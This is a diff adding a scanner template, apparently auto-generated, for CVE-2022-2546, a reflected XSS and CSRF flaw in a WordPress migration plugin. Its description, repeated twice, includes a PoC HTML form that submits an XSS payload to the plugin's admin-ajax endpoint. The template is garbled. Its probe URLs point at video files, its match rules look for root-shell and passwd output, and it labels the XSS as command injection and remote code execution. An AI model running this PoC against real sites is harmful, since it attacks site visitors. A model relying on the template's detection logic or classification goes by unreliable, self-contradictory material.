@@ -1,0 +1,136 @@
+Id:
+VulnIde: 'vuln-Tss-5507'
+Name: 'CVE-2022-2546-在Web页面生成时对输入的转义处理不恰当（跨站脚本）'
+CVEId: 'CVE-2022-2546'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/pt/cve-2022-2546/POC_2.mp4）'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/2022/08/wordpress-vulnerabilities-patch-roundup-august-2022.html）'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2022-2546-在Web页面生成时对输入的转义处理不恰当（跨站脚本）
+  
+  【复现要点（语料节选）】
+  %3Ch1%3E* 一体化WP迁移< 7.63 -未经验证的反射XSS + CSRF*%3C/h1%3E
+  %3Ch2%3E** 描述 **%3C/h2%3E
+  %3Cp%3E该插件使用了错误的内容类型，并且没有正确逃避ai1wm_select操作的响应，从而允许攻击者精心设计一个请求，当任何访问者提交该请求时，该请求将任意html或JavaScript注入到将在受害者会话中执行的响应中。%3C/p%3E
+  %3Cp%3E##概念证明%3C/p%3E
+  %3Cp%3E#** 攻击者 **%3C/p%3E
+  %3Cp%3E为了重现该缺陷，我们可以通过插件输出所有网站内容，并在输出文件名中插入无效名称。%3C/p%3E
+  %3Cp%3E[攻击者视频]%3C/p%3E
+  %3Cp%3E通过验证漏洞，可以将攻击与CSRF结合起来，这将迫使受害者的浏览器发送带有有效负载的请求。%3C/p%3E
+  %3Cp%3E#** 受害者 **%3C/p%3E
+  %3Cp%3E[受害者视频]（https://blog.hackingforce.com.br/pt/cve-2022-2546/POC_2.mp4）%3C/p%3E
+  %3Ch1%3E# 代码%3C/h1%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E<form action="https://example.com/wp-admin/admin-ajax.php?action=ai1wm_export&ai1wm_import=1" method="POST">
+   <!--
+   Note: The secret key must be obtained through other means.
+   It is stored in the site option `ai1wm_secret_key`, but is
+   static for the lifetime of the site.
+   -->
+   <input type="hidden" name="secret_key" value="[secret_key]">
+   <input type="hidden" name="ai1wm_manual_export" value="1">
+   <input type="hidden" name="archive" value="<img src=x onclick=alert('XSS')>">
+   <input type="submit" value="Get rich!">
+  </form>
+  %3C/pre%3E
+  %3Cp%3E##受影响的版本%3C/p%3E
+  %3Cp%3E一体化WP迁移< 7.63%3C/p%3E
+  %3Ch1%3E# 参考文献%3C/h1%3E
+  %3Cp%3E[
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-9467）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=109467
+  https://github.com/0xvinix/CVE-2022-2546
+  https://blog.hackingforce.com.br/pt/cve-2022-2546/POC_1.mp4
+  https://blog.hackingforce.com.br/pt/cve-2022-2546/POC_2.mp4
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2022-2546-在Web页面生成时对输入的转义处理不恰当（跨站脚本）
+    Description: |
+      【语料描述】CVE-2022-2546-在Web页面生成时对输入的转义处理不恰当（跨站脚本）
+      
+      【复现要点（语料节选）】
+      %3Ch1%3E* 一体化WP迁移< 7.63 -未经验证的反射XSS + CSRF*%3C/h1%3E
+      %3Ch2%3E** 描述 **%3C/h2%3E
+      %3Cp%3E该插件使用了错误的内容类型，并且没有正确逃避ai1wm_select操作的响应，从而允许攻击者精心设计一个请求，当任何访问者提交该请求时，该请求将任意html或JavaScript注入到将在受害者会话中执行的响应中。%3C/p%3E
+      %3Cp%3E##概念证明%3C/p%3E
+      %3Cp%3E#** 攻击者 **%3C/p%3E
+      %3Cp%3E为了重现该缺陷，我们可以通过插件输出所有网站内容，并在输出文件名中插入无效名称。%3C/p%3E
+      %3Cp%3E[攻击者视频]%3C/p%3E
+      %3Cp%3E通过验证漏洞，可以将攻击与CSRF结合起来，这将迫使受害者的浏览器发送带有有效负载的请求。%3C/p%3E
+      %3Cp%3E#** 受害者 **%3C/p%3E
+      %3Cp%3E[受害者视频]（https://blog.hackingforce.com.br/pt/cve-2022-2546/POC_2.mp4）%3C/p%3E
+      %3Ch1%3E# 代码%3C/h1%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E<form action="https://example.com/wp-admin/admin-ajax.php?action=ai1wm_export&ai1wm_import=1" method="POST">
+       <!--
+       Note: The secret key must be obtained through other means.
+       It is stored in the site option `ai1wm_secret_key`, but is
+       static for the lifetime of the site.
+       -->
+       <input type="hidden" name="secret_key" value="[secret_key]">
+       <input type="hidden" name="ai1wm_manual_export" value="1">
+       <input type="hidden" name="archive" value="<img src=x onclick=alert('XSS')>">
+       <input type="submit" value="Get rich!">
+      </form>
+      %3C/pre%3E
+      %3Cp%3E##受影响的版本%3C/p%3E
+      %3Cp%3E一体化WP迁移< 7.63%3C/p%3E
+      %3Ch1%3E# 参考文献%3C/h1%3E
+      %3Cp%3E[
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-9467）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-9467)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-9467). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
